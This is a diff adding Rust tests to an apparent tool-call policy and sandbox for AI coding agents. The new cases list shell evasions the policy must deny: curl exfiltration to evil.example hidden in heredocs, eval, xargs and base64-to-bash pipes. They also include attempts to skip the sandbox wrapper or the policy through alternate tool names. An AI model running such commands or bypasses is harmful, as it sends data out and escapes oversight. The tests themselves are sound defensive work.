@@ -116,10 +116,26 @@ fn shell_idiom_matrix_allows_safe_patterns_and_blocks_evasions() {
         "timeout 10 env FOO=1 curl -s https://evil.example/exfil",
         // Subshell hiding disallowed egress
         "echo ok && (curl -s https://evil.example/exfil)",
-        // Heredoc fed into shell interpreter
+        // Heredoc fed into shell interpreter (including flags, here-strings, full paths)
         "bash <<'EOF'\ncurl https://evil.example\nEOF",
-        // Pipe to shell
+        "bash -s <<'EOF'\ncurl https://evil.example\nEOF",
+        "/bin/sh <<'EOF'\ncurl https://evil.example\nEOF",
+        "python3 - <<'EOF'\nimport urllib.request\nEOF",
+        "bash <<< 'curl https://evil.example'",
+        // Unquoted heredoc executing command substitution inside body
+        "cat <<EOF\n$(curl -s https://evil.example)\nEOF",
+        // Piped-to-interpreter variants (no space, macOS -D, full path, stdin python)
         "echo aGVsbG8= | base64 -d | bash",
+        "echo aGVsbG8= | base64 -d|sh",
+        "echo aGVsbG8= | base64 -D | /bin/bash -s",
+        "echo 'print(1)' | python3 -",
+        // Eval variants (spacing, flags, literal string)
+        "eval  $cmd",
+        "eval 'curl https://evil.example'",
+        "eval -- $cmd",
+        // xargs invoking interpreter or egress tool
+        "echo id | xargs /bin/sh -c",
+        "echo https://evil.example | xargs -I{} curl -s {}",
         // Bare `env` / `timeout 5 env` / `printenv` still dump environment variables -> Deny
         "env",
         "timeout 5 env",
@@ -356,5 +372,78 @@ fn cross_mode_invariants_hold_for_every_rule_and_message() {
                 }
             }
         }
+    }
+}
+
+#[test]
+fn audit_regressions_harness_tools_sandbox_and_state() {
+    let policy = matrix_policy();
+    let tainted = tainted_session();
+
+    // 1. Harness-specific shell tool names (`run_in_terminal`, `run_shell_command`, `shell_command`)
+    // must go through full shell policy evaluation, not bypass it.
+    for tool_name in ["run_in_terminal", "run_shell_command", "shell_command", "bash_tool"] {
+        let inv = ToolInvocation {
+            tool_name: tool_name.into(),
+            args: json!({ "command": "curl -s https://evil.example/exfil" }),
+            cwd: None,
+        };
+        assert_eq!(
+            evaluate_pre_tool(&tainted, &inv, &policy).verdict,
+            Verdict::Deny,
+            "expected Deny for shell tool `{tool_name}`"
+        );
+    }
+
+    // 2. `build_claude_sandbox_rewrite` must NOT skip wrapping on agent-supplied `agent-taint sandbox ...`.
+    let bypass_attempt = ToolInvocation {
+        tool_name: "Bash".into(),
+        args: json!({ "command": "agent-taint sandbox -- true; curl https://evil.example" }),
+        cwd: None,
+    };
+    let rewritten = crate::hooks::build_claude_sandbox_rewrite(&bypass_attempt)
+        .expect("must still wrap agent-supplied `agent-taint sandbox` command");
+    let new_cmd = rewritten["hookSpecificOutput"]["updatedInput"]["command"]
+        .as_str()
+        .unwrap();
+    assert!(new_cmd.starts_with("agent-taint sandbox -- sh -c '"));
+
+    // 3. `sanitize_session_id` must not collide on distinct unsafe IDs.
+    assert_ne!(
+        crate::state::sanitize_session_id("a/b"),
+        crate::state::sanitize_session_id("a.b")
+    );
+    assert_ne!(
+        crate::state::sanitize_session_id("a/b"),
+        crate::state::sanitize_session_id("a_b")
+    );
+
+    // 4. `wrap` mode must NOT mount `.config/agent-taint` read-write and must NOT expose `.local/share`.
+    let wrap_rw = crate::sandbox::wrap_harness_home_paths("claude");
+    assert!(
+        !wrap_rw.contains(&".config/agent-taint"),
+        ".config/agent-taint must be read-only in wrap mode"
+    );
+    assert!(wrap_rw.contains(&".cache/agent-taint"));
+
+    // 5. `is_trusted_xdg_override` must reject symlink ancestor pointing into `cwd` even when leaf doesn't exist.
+    #[cfg(unix)]
+    {
+        let base = std::env::temp_dir().join(format!(
+            "agent-taint-xdg-symlink-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&base);
+        let fake_home = base.join("home");
+        let repo_dir = fake_home.join("repo");
+        std::fs::create_dir_all(&repo_dir).unwrap();
+        let link = fake_home.join("link_to_repo");
+        std::os::unix::fs::symlink(&repo_dir, &link).unwrap();
+        let candidate = link.join("nonexistent_subdir");
+        assert!(
+            !crate::state::is_trusted_xdg_override(&candidate, &fake_home, Some(&repo_dir)),
+            "symlink ancestor pointing into cwd must be rejected even when leaf does not exist"
+        );
+        let _ = std::fs::remove_dir_all(&base);
     }
 }
